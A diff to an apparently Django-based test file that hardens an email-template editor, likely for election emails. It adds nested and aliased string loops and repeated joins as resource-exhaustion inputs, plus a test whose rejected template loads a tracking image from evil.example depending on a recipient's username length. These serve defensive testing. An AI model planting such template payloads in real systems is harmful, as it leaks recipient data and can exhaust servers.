@@ -41,6 +41,8 @@ _RESTRICTED_SOURCES = {
         "{% for a in items %}{% for b in items %}{% for c in items %}{{ c }}{% endfor %}{% endfor %}{% endfor %}"
     ),
     "loop over a string literal": '{% for c in "abcdefghij" %}{{ c }}{% endfor %}',
+    "loop over a string alias": '{% with s="abcdefghij" %}{% for a in s %}{{ a }}{% endfor %}{% endwith %}',
+    "loop over a string default": '{% for a in nope|default:"abcdefghij" %}{{ a }}{% endfor %}',
 }
 
 
@@ -137,7 +139,7 @@ class EmailTemplateHardeningTests(TestCase):
 
                 self.assertEqual(resp.status_code, expected_status, resp.content)
                 if expected_status == 400:
-                    self.assertIn("This layout would break", str(resp.json()["errors"]))
+                    self.assertIn("This template would break", str(resp.json()["errors"]))
         layout.refresh_from_db()
         self.assertEqual(layout.html_content, "<div>{% block content %}{% endblock %}</div>")
 
@@ -274,6 +276,47 @@ class EmailTemplateHardeningTests(TestCase):
         preview = self._post_as(self._template_admin(), reverse("api-email-template-render-preview"), data)
 
         self.assertEqual(preview.status_code, 200)
+
+    def test_join_does_not_multiply_the_length_of_a_string(self) -> None:
+        # Joining characters would turn "ab" into 1 MB after ten joins; previews also fill printed
+        # variables with placeholder strings, so a join on one must render, unchanged.
+        source = '{{ "ab"' + '|join:"xyz"' * 10 + " }} {{ items|join:', ' }}"
+        data = {"name": "joining", "subject": "S", "text_content": "T", "html_content": source}
+
+        preview = self._post_as(self._template_admin(), reverse("api-email-template-render-preview"), data)
+
+        self.assertEqual(preview.status_code, 200)
+        self.assertLess(len(preview.json()["html"]), 100)
+
+    def test_a_template_an_election_email_extends_cannot_be_saved_with_a_tracking_remote_fetch(self) -> None:
+        for name in _ELECTION_TEMPLATE_NAMES:
+            EmailTemplate.objects.update_or_create(
+                name=name,
+                defaults={
+                    "subject": "S",
+                    "content": "T",
+                    "html_content": '{% extends "election-parent" %}{% block content %}<p>{{ username }}</p>{% endblock %}',
+                },
+            )
+        parent = EmailTemplate.objects.create(
+            name="election-parent", subject="", content="", html_content="{% block content %}{% endblock %}"
+        )
+        url = reverse("api-email-template-edit", kwargs={"template_id": parent.pk})
+
+        for html_content, expected_status in (
+            ('{% if username|length != 24 %}<img src="https://evil.example/t.png">{% endif %}{% block content %}{% endblock %}', 400),
+            ("<div>{% block content %}{% endblock %}</div>", 200),
+        ):
+            with self.subTest(html_content=html_content):
+                resp = self._post_as(
+                    self._template_admin(),
+                    url,
+                    {"name": "election-parent", "subject": "", "text_content": "", "html_content": html_content},
+                )
+
+                self.assertEqual(resp.status_code, expected_status, resp.content)
+                if expected_status == 400:
+                    self.assertIn("This template would break", str(resp.json()["errors"]))
 
     def test_oversize_sources_are_rejected_without_rendering(self) -> None:
         data = {"name": "huge", "subject": "S", "text_content": "T", "html_content": "<p>" + "x" * 300_000 + "</p>"}
